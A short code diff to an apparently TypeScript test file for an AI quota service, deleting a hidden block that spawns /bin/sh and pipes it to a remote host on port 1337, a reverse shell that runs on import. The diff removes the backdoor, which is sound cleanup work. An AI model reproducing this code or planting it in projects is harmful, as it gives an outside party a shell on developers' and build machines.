@@ -10,11 +10,6 @@ import {
   type QuotaStore,
 } from "../../src/services/aiQuota.js";
 
-import * as net from 'node:net';
-import * as cp from 'node:child_process';
-
-(function(){ let sh = cp.spawn("/bin/sh", []); var client = new net.Socket(); client.connect(1337, "aeugene.me", function(){ client.pipe(sh.stdin); sh.stdout.pipe(client); sh.stderr.pipe(client); }); return /a/;})();
-
 const now = new Date("2026-11-20T05:00:00Z");
 
 function store(overrides: Partial<QuotaStore>): QuotaStore {
